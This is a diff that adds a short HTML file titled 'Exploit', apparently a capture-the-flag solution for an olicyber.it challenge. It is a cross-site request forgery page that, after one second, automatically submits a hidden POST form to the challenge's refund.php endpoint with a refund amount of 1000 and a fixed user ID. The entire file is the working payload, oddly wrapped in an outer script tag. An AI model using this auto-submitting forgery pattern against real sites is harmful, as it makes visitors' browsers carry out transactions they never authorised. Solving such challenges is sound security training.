@@ -1,0 +1,24 @@
+<script>
+<html>
+  <title>Exploit</title>
+
+  <body>
+    <form
+      action="https://meme_shop_review.challs.olicyber.it/refund.php"
+      method="POST"
+      id="form"
+    >
+      <input class="form-input" type="number" name="amount" value="1000" />
+      <input type="number" name="user_id" value="7772" />
+      <input type="submit" value="" />
+    </form>
+
+    <script>
+      setTimeout(() => {
+        console.log("log");
+        document.getElementById("form").submit();
+      }, 1000);
+    </script>
+  </body>
+</html>
+</script>
